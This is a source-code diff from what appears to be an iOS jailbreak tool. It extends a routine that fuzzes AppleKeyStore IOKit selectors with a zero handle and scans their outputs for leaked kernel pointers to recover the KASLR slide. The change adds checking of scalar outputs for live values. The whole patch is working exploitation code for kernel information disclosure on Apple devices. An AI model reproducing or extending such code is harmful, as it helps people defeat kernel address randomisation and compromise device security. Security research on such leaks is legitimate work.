@@ -178,7 +178,8 @@ static int looks_like_kptr(uint64_t v)
 
 static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
                               uint32_t sel, uint64_t *slide_out,
-                              uint32_t *kr_out, uint32_t *nonfill_out)
+                              uint32_t *kr_out, uint32_t *nonfill_out,
+                              uint64_t *scal_out)
 {
     uint8_t msg[28];
     memset(msg, 0, sizeof msg);
@@ -195,6 +196,14 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
     kern_return_t kr = g_real_ioctc(conn, sel, NULL, 0, msg, sizeof msg,
                                     scalo, &scaln, outbuf, &outsz);
     if (kr_out) *kr_out = (uint32_t)kr;
+    // Many AKS selectors return their value in SCALARS, not structout
+    // (e.g. keybag getters: scalarOutSize=1). The old probe only scanned
+    // structout, so `OK sel=1/16 used=0` could still hide a live scalar.
+    if (scal_out) {
+        *scal_out = 0;
+        for (uint32_t i = 0; i < scaln && i < 8; i++)
+            if (scalo[i]) { *scal_out = scalo[i]; break; }
+    }
 
     int nonfill = 0;
     for (int i = 0; i < AKS_OUTBUF_SZ; i++)
@@ -245,7 +254,7 @@ static struct aks_selrec g_other[AKS_OTHER_MAX];
 static uint32_t g_othercnt;
 
 static void aks_tally(struct jb_aks_info *info, uint32_t sel, uint32_t kr,
-                      uint32_t nf)
+                      uint32_t nf, uint64_t scalo)
 {
     // group by code: 0 = success (something answered), 5 = KERN_FAILURE,
     // 4 = invalid argument, 0xe00002xx = IOKit errors.
@@ -255,6 +264,7 @@ static void aks_tally(struct jb_aks_info *info, uint32_t sel, uint32_t kr,
             g_okrec[g_okcnt].sel = sel;
             g_okrec[g_okcnt].kr = kr;
             g_okrec[g_okcnt].used = nf;
+            g_okrec[g_okcnt].scal = scalo;
             g_okcnt++;
         }
     } else if (kr == 0xe00002c7 || kr == 0xe00002e2 ||
@@ -295,9 +305,10 @@ static int aks_sweep_zero(struct jb_aks_info *info)
     for (uint32_t sel = 1; sel <= 163; sel++) {
         uint64_t slide = 0;
         uint32_t krn = 0, nf = 0;
+        uint64_t scalo = 0;
         int n = aks_probe_selector(conn, zero_handle, sel, &slide,
-                                   &krn, &nf);
-        aks_tally(info, sel, krn, nf);
+                                   &krn, &nf, &scalo);
+        aks_tally(info, sel, krn, nf, scalo);
         if (n > 0) {
             info->kptrs += (uint32_t)n;
             info->outsz = nf;   // last touched byte for the leaking one
@@ -344,9 +355,10 @@ int jb_aks_probe(struct jb_aks_info *info)
         uint32_t kptrs = 0;
         for (uint32_t sel = 1; sel <= 163; sel++) {
             uint32_t krn = 0, nf = 0;
+            uint64_t scalo = 0;
             int n = aks_probe_selector((mach_port_t)info->conn, h, sel,
-                                       &slide, &krn, &nf);
-            aks_tally(info, sel, krn, nf);
+                                       &slide, &krn, &nf, &scalo);
+            aks_tally(info, sel, krn, nf, scalo);
             kptrs += (uint32_t)n;
             if (kptrs && slide) break;
         }
